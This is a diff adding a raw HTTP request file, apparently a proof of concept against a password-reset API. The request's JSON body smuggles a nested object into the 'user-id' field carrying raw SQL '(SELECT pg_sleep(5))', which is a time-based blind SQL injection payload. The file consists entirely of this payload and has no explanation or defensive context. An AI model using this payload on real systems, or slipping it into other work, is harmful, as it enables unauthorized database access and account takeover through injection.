@@ -1,0 +1,5 @@
+POST /api/session/reset_password HTTP/1.1
+Host: 
+Content-Type: application/json
+
+{"token":"test","password":"test@123Q","user-id":{"select":{"raw":"(SELECT pg_sleep(5))"}}}
